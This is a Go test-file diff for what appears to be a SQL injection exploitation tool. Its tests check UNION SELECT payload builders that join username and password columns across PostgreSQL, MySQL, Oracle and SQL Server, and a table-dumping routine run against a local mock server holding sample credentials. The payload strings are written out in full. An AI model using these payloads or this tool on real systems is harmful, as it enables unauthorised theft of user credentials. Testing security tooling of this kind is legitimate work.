@@ -2,6 +2,7 @@ package union
 
 import (
 	"context"
+	"html"
 	"net/http"
 	"net/http/httptest"
 	"regexp"
@@ -336,5 +337,115 @@ func TestDetectTextColumnNeedsAColumnCount(t *testing.T) {
 	if _, err := DetectTextColumn(context.Background(), cfg, config.NewRunState(), client,
 		Ctx{}, 0, "x"); err == nil {
 		t.Fatal("expected an error when the column count is unknown")
+	}
+}
+
+func TestConcatExprIsBackendNative(t *testing.T) {
+	for _, tc := range []struct{ backend, want string }{
+		{"PostgreSQL", "COALESCE(CAST(username AS TEXT),'')||'~'||COALESCE(CAST(password AS TEXT),'')"},
+		{"MySQL", "CONCAT(IFNULL(CAST(username AS CHAR),''),'~',IFNULL(CAST(password AS CHAR),''))"},
+		{"Oracle", "NVL(CAST(username AS VARCHAR2(4000)),'')||'~'||NVL(CAST(password AS VARCHAR2(4000)),'')"},
+		{"Microsoft SQL Server", "ISNULL(CAST(username AS NVARCHAR(4000)),'')+'~'+ISNULL(CAST(password AS NVARCHAR(4000)),'')"},
+	} {
+		if got := concatExpr(tc.backend, []string{"username", "password"}, "~"); got != tc.want {
+			t.Errorf("%s:\n got  %s\n want %s", tc.backend, got, tc.want)
+		}
+	}
+}
+
+// Without the coalesce a single NULL field annihilates the whole concatenation
+// on every back end bar MySQL's CONCAT_WS, so one empty password silently drops
+// that user's row instead of showing an empty field.
+func TestConcatExprCoalescesEveryColumn(t *testing.T) {
+	got := concatExpr("PostgreSQL", []string{"a", "b", "c"}, "|")
+	if strings.Count(got, "COALESCE") != 3 {
+		t.Fatalf("not every column coalesced: %s", got)
+	}
+	if strings.Count(got, "CAST(") != 3 {
+		t.Fatalf("not every column cast to text: %s", got)
+	}
+}
+
+func TestDumpPayloadFencesTheRowAndNamesTheTable(t *testing.T) {
+	got := DumpPayload("' ", "-- ", "PostgreSQL", "users",
+		[]string{"username", "password"}, 2, 2, "MARK", "SEP")
+	want := "' UNION SELECT NULL,'MARK'||COALESCE(CAST(username AS TEXT),'')||'SEP'||" +
+		"COALESCE(CAST(password AS TEXT),'')||'MARK' FROM users-- "
+	if got != want {
+		t.Fatalf("\n got  %s\n want %s", got, want)
+	}
+}
+
+// dumpTarget renders the fenced value the way an application renders any other
+// row: HTML-escaped, inside markup, alongside the reflected payload.
+func dumpTarget(rows [][2]string) *httptest.Server {
+	re := regexp.MustCompile(`(?is)UNION SELECT NULL,'([A-Za-z]+)'\|\|.*?\|\|'([A-Za-z]+)'\|\|.*?\|\|'([A-Za-z]+)' FROM users`)
+	return httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		v := r.URL.Query().Get("category")
+		m := re.FindStringSubmatch(v)
+		if m == nil {
+			_, _ = w.Write([]byte("<html><body><p>" + html.EscapeString(v) + "</p>rows: gift</body></html>"))
+			return
+		}
+		marker, sep := m[1], m[2]
+		var b strings.Builder
+		// The echo of the request comes first, exactly as the real target does.
+		b.WriteString("<html><body><p>" + html.EscapeString(v) + "</p>")
+		for _, row := range rows {
+			b.WriteString("<th>" + html.EscapeString(marker+row[0]+sep+row[1]+marker) + "</th>")
+		}
+		b.WriteString("</body></html>")
+		_, _ = w.Write([]byte(b.String()))
+	}))
+}
+
+func TestDumpTableReadsFencedRows(t *testing.T) {
+	srv := dumpTarget([][2]string{
+		{"administrator", "s3cr3t"},
+		{"wiener", "peter"},
+		{"o'brien", "quote'd"},
+	})
+	defer srv.Close()
+
+	cfg := config.DefaultConfig()
+	cfg.URL = srv.URL + "/filter?category=Pets"
+	client, _ := request.NewClient("", true, cfg.Timeout)
+	res, err := DumpTable(context.Background(), cfg, config.NewRunState(), client, Ctx{
+		Inject: inject.InjectCtx{
+			URL:           cfg.URL,
+			Parameter:     request.Parameter{Key: "category", Value: "Pets"},
+			InjectionType: "GET",
+		},
+		Base:   &request.HTTPResponse{StatusCode: 200},
+		Prefix: "' ", Suffix: "-- ", Backend: "PostgreSQL",
+	}, "users", []string{"username", "password"}, 2, 2)
+	if err != nil {
+		t.Fatalf("DumpTable: %v", err)
+	}
+	if len(res.Rows) != 3 {
+		t.Fatalf("got %d rows, want 3: %v", len(res.Rows), res.Rows)
+	}
+	if res.Rows[0][0] != "administrator" || res.Rows[0][1] != "s3cr3t" {
+		t.Errorf("row 0 = %v", res.Rows[0])
+	}
+	// HTML entities have to be decoded, or an apostrophe comes back as &#39;.
+	if res.Rows[2][0] != "o'brien" || res.Rows[2][1] != "quote'd" {
+		t.Errorf("row 2 = %v, want [o'brien quote'd]", res.Rows[2])
+	}
+	if res.Truncated != 0 {
+		t.Errorf("Truncated = %d", res.Truncated)
+	}
+}
+
+func TestDumpTableRequiresColumnsAndAValidPosition(t *testing.T) {
+	cfg := config.DefaultConfig()
+	client, _ := request.NewClient("", true, cfg.Timeout)
+	if _, err := DumpTable(context.Background(), cfg, config.NewRunState(), client,
+		Ctx{}, "users", nil, 1, 2); err == nil {
+		t.Error("expected an error with no columns named")
+	}
+	if _, err := DumpTable(context.Background(), cfg, config.NewRunState(), client,
+		Ctx{}, "users", []string{"username"}, 3, 2); err == nil {
+		t.Error("expected an error for a position outside the column count")
 	}
 }
